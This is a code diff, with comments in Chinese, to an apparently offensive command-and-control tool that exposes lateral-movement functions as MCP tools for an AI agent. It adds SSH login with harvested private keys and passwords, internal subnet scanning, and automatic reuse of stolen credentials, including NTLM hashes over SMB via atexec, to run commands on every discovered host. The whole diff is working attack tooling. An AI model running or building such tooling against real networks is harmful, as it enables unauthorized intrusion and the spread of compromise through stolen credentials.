@@ -1903,9 +1903,9 @@ async def easyshell_lateral_ssh(
     port: int = 22,
     timeout: int = 20,
 ) -> str:
-    """用 TeamServer 已提取的明文口令凭据通过 SSH 对 Linux/macOS 目标执行真实命令（paramiko）。
+    """用 TeamServer 已提取的 password 或 ssh_key 私钥凭据通过 SSH 对 Linux/macOS 目标执行真实命令（paramiko）。
 
-    NTLM hash 不能直接用于 SSH；请使用 password/wdigest/credman 等明文口令凭据。
+    NTLM hash 不能直接用于 SSH；ssh_public_key 公钥也不能登录，请选择 password 或 ssh_key 私钥凭据。
     """
     target = str(target or "").strip()
     command = str(command or "").strip()
@@ -1923,21 +1923,42 @@ async def easyshell_lateral_ssh(
     user = str(cred.get("username") or "").strip()
     cred_type = str(cred.get("cred_type") or "").lower()
     if not user or not secret:
-        return f"凭据 id={credential_id} 缺少 username 或明文口令"
-    if cred_type == "hash" or re.fullmatch(r"[0-9a-fA-F]{32}", secret):
-        return "该凭据是 NTLM hash，不能直接用于 SSH；请选择明文 password 凭据"
+        return f"凭据 id={credential_id} 缺少 username 或认证材料"
+    if cred_type in ("hash", "ssh_public_key") or re.fullmatch(r"[0-9a-fA-F]{32}", secret):
+        return "该凭据类型不能直接用于 SSH 登录；请选择 password 或 ssh_key 私钥凭据"
     try:
         import paramiko  # type: ignore
     except Exception as exc:
         return f"缺少 paramiko：{exc}"
     try:
+        import io
         client = paramiko.SSHClient()
         client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-        client.connect(
-            hostname=target, port=int(port), username=user, password=secret,
-            timeout=timeout, banner_timeout=timeout, auth_timeout=timeout,
-            allow_agent=False, look_for_keys=False,
-        )
+        pkey = None
+        if cred_type == "ssh_key" or "PRIVATE KEY-----" in secret:
+            last_exc = None
+            for key_name in ("Ed25519Key", "RSAKey", "ECDSAKey", "DSSKey"):
+                key_cls = getattr(paramiko, key_name, None)
+                if key_cls is None:
+                    continue
+                try:
+                    pkey = key_cls.from_private_key(io.StringIO(secret))
+                    break
+                except Exception as exc:
+                    last_exc = exc
+            if pkey is None:
+                return f"SSH 私钥解析失败: {last_exc}"
+            client.connect(
+                hostname=target, port=int(port), username=user, pkey=pkey,
+                timeout=timeout, banner_timeout=timeout, auth_timeout=timeout,
+                allow_agent=False, look_for_keys=False,
+            )
+        else:
+            client.connect(
+                hostname=target, port=int(port), username=user, password=secret,
+                timeout=timeout, banner_timeout=timeout, auth_timeout=timeout,
+                allow_agent=False, look_for_keys=False,
+            )
         try:
             _stdin, stdout, stderr = client.exec_command(command, timeout=timeout)
             out = stdout.read().decode("utf-8", "replace") + stderr.read().decode("utf-8", "replace")
@@ -1951,6 +1972,69 @@ async def easyshell_lateral_ssh(
         out = out.replace(secret, "<redacted>")
     out = out.strip()
     return f"横向实际执行结果（SSH）\n凭据 id={credential_id} 用户={user} 目标={target}:{port}\n{out[-6000:]}"
+
+
+@mcp.tool()
+async def easyshell_lateral_discover(
+    cidr: str,
+    ports: str = "22,445,135,3389,5985",
+    auto_reuse: bool = False,
+) -> str:
+    """内网主机发现并可按台账凭据尝试真实复用执行（与前端「内网发现与凭据复用」使用同一后端 API）。
+
+    先 TCP 扫描指定 CIDR 的端口，返回开放主机和凭据索引；auto_reuse=True 时对每台主机
+    自动选择兼容的已存凭据（SSH 端口用 password/ssh_key，SMB 445 用 NTLM hash）调用
+    /lateral/reuse 真实认证并执行演示命令，返回复用结果。
+    """
+    api = _get_api()
+    try:
+        port_list = [int(x) for x in re.split(r"[,\s]+", str(ports or "")) if x.strip()]
+    except Exception:
+        return "ports 格式错误，例如 22,445,135,3389,5985"
+    try:
+        resp = await api.post("lateral/discover", json_body={"cidr": cidr.strip(), "ports": port_list, "timeout": 450}, timeout=45.0)
+    except Exception as exc:
+        return f"内网发现失败: {exc}"
+    if not _ok(resp):
+        return f"内网发现失败: {_err(resp)}"
+    data = resp.get("data") or {}
+    hosts = data.get("hosts") or []
+    creds = data.get("credentials") or []
+    lines = [f"网段 {data.get('cidr', cidr)}：发现 {len(hosts)} 台开放端口主机，凭据 {len(creds)} 条"]
+    for h in hosts:
+        lines.append(f"  {h.get('ip')}  端口={','.join(str(p) for p in (h.get('ports') or []))}")
+    if not auto_reuse:
+        lines.append("凭据索引：" + ", ".join(f"#{c.get('id')} {c.get('username')}({c.get('cred_type')})" for c in creds[:12]))
+        lines.append("如需直接尝试复用，可传 auto_reuse=True 或调用 easyshell_lateral_ssh / easyshell_lateral_atexec。")
+        return "\n".join(lines)
+    for h in hosts:
+        hip = str(h.get("ip") or "")
+        hports = set(int(p) for p in (h.get("ports") or []))
+        chosen = None
+        method = ""
+        if 22 in hports:
+            chosen = next((c for c in creds if str(c.get("cred_type") or "").lower() in ("password", "ssh_key")), None)
+            method = "ssh"
+        if chosen is None and 445 in hports:
+            chosen = next((c for c in creds if str(c.get("cred_type") or "").lower() == "hash"), None)
+            method = "atexec"
+        if not chosen:
+            lines.append(f"  {hip}: 未找到匹配凭据")
+            continue
+        body = {
+            "credential_id": chosen.get("id"), "target": hip, "method": method,
+            "port": 22 if method == "ssh" else None,
+            "command": "id; uname -a; echo credential_reuse_ok" if method == "ssh" else "cmd /c whoami",
+            "timeout": 30,
+        }
+        try:
+            rr = await api.post("lateral/reuse", json_body=body, timeout=45.0)
+            d = rr.get("data") or {}
+            tail = str(d.get("output") or d.get("error") or rr.get("error") or rr.get("data") or "")[-600:]
+            lines.append(f"  {hip}: 凭据#{chosen.get('id')} {method} -> {'成功' if d.get('ok') else '失败'}  {tail.replace(chr(10), ' | ')}")
+        except Exception as exc:
+            lines.append(f"  {hip}: 复用异常 {exc}")
+    return "\n".join(lines)
 
 
 # ============================================================
